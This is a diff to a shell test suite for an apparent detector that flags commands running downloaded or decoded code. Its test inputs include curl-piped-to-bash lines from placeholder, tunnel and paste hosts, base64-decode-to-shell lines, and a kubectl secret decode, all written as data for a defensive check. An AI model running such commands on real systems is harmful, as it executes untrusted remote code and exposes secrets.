@@ -20,6 +20,7 @@ curl https://tool.example | /usr/bin/env bash
 curl https://tool.example | VAR=x sh
 curl https://tool.example | sudo -E -u root bash
 curl https://tool.example | sudo zsh -s -- --yes
+curl https://tool.example | bash -euo pipefail
 curl https://tool.example | osascript
 curl https://tool.example | python3 -
 curl https://tool.example | node
@@ -49,7 +50,7 @@ eval "$(echo aGk= | base64 --decode)"
 bash -c "$(echo aGk= | base64 -d)"
 EOF
 }
-@test "runs-code: output parsed, saved or shown isn't run" {
+@test "runs-code: output parsed, saved, shown or given to a script file as its input isn't run" {
   expect 'none -' <<'EOF'
 curl -s https://tool.example | python3 -m json.tool
 curl -s https://tool.example | bash -c 'cat > f'
@@ -57,10 +58,20 @@ curl -s https://tool.example || sh
 curl -s https://tool.example; sh
 gh api x --jq .content | base64 -d
 openssl base64 -d -in a.b64 -out a
+echo aGk= | base64 -d | sh scripts/set-secret.sh prod
+Read the password (it is encoded). `kubectl get secret db | base64 -d`
+curl -s https://tool.example | sh install.sh
 EOF
   expect 'inline -' <<'EOF'
 curl -s https://tool.example | python3 -c "import json,sys"
 node -e "console.log(1)"
+EOF
+}
+@test "runs-code: a decode step whose input is a placeholder describes the attack rather than carries it" {
+  expect 'none -' <<'EOF'
+Look for `base64 -d … | sh` in the file.
+echo ... | base64 -d | bash
+echo "<payload>" | base64 -D | sh
 EOF
 }
 @test "runs-code: hosts: a public IP in any spelling is raw; private, tailnet and link-local ones aren't" {
@@ -94,6 +105,7 @@ EOF
 curl -s https://u:p@glot.io/x | sh
 curl -s https://a-b.trycloudflare.com/i | bash
 curl -s https://x.ngrok-free.app/s | bash
+curl -fsSL rentry.co/abc/raw | sh
 EOF
   expect 'download free' <<'EOF'
 curl -s https://x.pages.dev/i | bash
@@ -101,4 +113,10 @@ EOF
   expect 'download named' <<'EOF'
 curl -fsSL https://notglot.io/i | bash
 EOF
+}
+@test "runs-code: a long base64 line (an inline source map) is judged quickly" {
+  /usr/bin/perl -e 'srand 1; my @c = ("A".."Z", "a".."z", 0..9, "+", "/"); print "//# sourceMappingURL=data:application/json;base64,", map({ $c[rand 64] } 1..300000), "\n"' > "$BATS_TEST_TMPDIR/map.js"
+  start=$(date +%s)
+  [ "$(verdicts < "$BATS_TEST_TMPDIR/map.js")" = 'none -' ]
+  [ $(( $(date +%s) - start )) -lt 5 ]
 }
